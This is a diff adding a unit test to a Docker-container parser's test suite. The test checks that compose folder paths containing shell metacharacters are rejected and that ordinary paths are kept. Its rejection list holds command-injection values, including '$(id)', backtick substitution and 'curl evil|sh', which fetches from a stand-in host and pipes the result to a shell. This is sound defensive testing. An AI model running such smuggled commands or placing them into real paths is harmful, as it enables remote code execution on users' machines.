@@ -202,6 +202,19 @@ class ParserTests(unittest.TestCase):
             with self.assertRaises(parse.ParseError, msg=bad):
                 parse.parse_docker_containers(bad)
 
+    def test_a_compose_folder_with_shell_characters_is_dropped(self):
+        # The folder is shown and copied for a terminal, so nothing a shell would act on may pass.
+        hostile = ["/tmp/$(id)", "/tmp/proj;curl evil|sh", "/tmp/`id`", "/tmp/a&b", "/tmp/a>b", "/tmp/a<b",
+                   "/tmp/{a,b}", "/tmp/a*", "/tmp/a?", "/tmp/a!b", "/tmp/'q'", '/tmp/"q"', "/tmp/a\\b", "/tmp/a(b)",
+                   "/tmp/a\x1bb", "/tmp/a#b"]
+        for folder in hostile:
+            with self.subTest(folder):
+                line = self.line(container_id(1), "/web", image_id(1), "nginx", "true", "site", folder)
+                self.assertIsNone(parse.parse_docker_containers(line)[0]["folder"])
+        for folder in ("/home/alice/my site", "/srv/app-1/compose_v2", "/home/alice/Café"):
+            line = self.line(container_id(1), "/web", image_id(1), "nginx", "true", "site", folder)
+            self.assertEqual(parse.parse_docker_containers(line)[0]["folder"], folder)
+
     def test_image_lines_give_the_build_time_size_and_docker_shaped_tags(self):
         text = self.line(image_id(1), "2024-01-03T04:05:06.123456789Z", "1234", '["nginx:latest","<none>:<none>"]',
                          '["nginx@' + image_id(1) + '"]')
